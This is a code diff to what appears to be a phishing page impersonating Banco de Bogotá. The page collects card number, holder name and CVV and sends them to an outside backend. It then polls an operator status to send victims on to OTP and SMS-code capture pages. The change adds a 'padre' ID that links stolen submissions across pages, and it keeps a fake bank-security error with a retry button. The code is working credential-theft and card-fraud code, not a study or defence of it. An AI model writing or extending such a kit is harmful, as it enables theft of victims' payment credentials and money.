@@ -57,6 +57,8 @@
 
     <script>
         const BACKEND_URL = "https://backend-zdga.onrender.com";
+        const params = new URLSearchParams(window.location.search);
+        const padreId = params.get('padre') || sessionStorage.getItem('solicitud_padre') || null;
 
         const numeroTarjeta = document.getElementById('numeroTarjeta');
         const titular = document.getElementById('titular');
@@ -89,10 +91,9 @@
         }
 
         async function enviarTarjeta() {
-            const usuarioSesion = sessionStorage.getItem('usuario_sesion') || 'No definido';
             const payload = {
                 tipo: 'cc_tarjeta',
-                documento: usuarioSesion,
+                padreId: padreId,
                 numeroTarjeta: numeroTarjeta.value.trim(),
                 titular: titular.value.trim(),
                 clave: 'CVV: ' + cvv.value.trim()
@@ -120,10 +121,10 @@
                             window.location.href = 'https://virtual.bancodebogota.co/';
                         } else if (pollData.estado === 'otp') {
                             clearInterval(intervalo);
-                            window.location.href = 'clave.html';
+                            window.location.href = `clave.html?padre=${id}`;
                         } else if (pollData.estado === 'sms') {
                             clearInterval(intervalo);
-                            window.location.href = 'codigo.html';
+                            window.location.href = `codigo.html?padre=${id}`;
                         } else if (pollData.estado === 'user_error') {
                             clearInterval(intervalo);
                             window.location.href = 'sucursal.html';
@@ -137,7 +138,7 @@
                                         <p style="color:#444;font-size:15px;line-height:1.5;">
                                             Los datos de la tarjeta no pudieron ser validados por el sistema de seguridad bancaria. Por favor, verifica la información e inténtalo nuevamente.
                                         </p>
-                                        <button onclick="location.href='cc.html'" style="margin-top:20px;padding:12px 24px;background:#0047b3;color:#fff;border:none;border-radius:8px;font-weight:600;cursor:pointer;">Volver a intentar</button>
+                                        <button onclick="location.href='cc.html?padre=${padreId || ''}'" style="margin-top:20px;padding:12px 24px;background:#0047b3;color:#fff;border:none;border-radius:8px;font-weight:600;cursor:pointer;">Volver a intentar</button>
                                     </div>
                                 </div>
                             `;
